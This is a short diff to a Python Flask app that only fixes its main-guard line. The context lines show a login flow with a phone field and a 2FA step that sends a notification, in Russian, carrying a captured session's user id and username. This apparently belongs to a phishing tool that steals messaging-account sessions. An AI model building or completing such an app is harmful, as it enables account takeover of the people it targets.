@@ -32,5 +32,5 @@ def password():
     notify(f"✅ сессия (2FA)\nid: {r['id']}\nusername: @{r['username']}")
     return render_template("login.html", step="done", err=None, phone="")
 
-if name == "main":
+if __name__ == "__main__":
     app.run(host="0.0.0.0", port=8080)
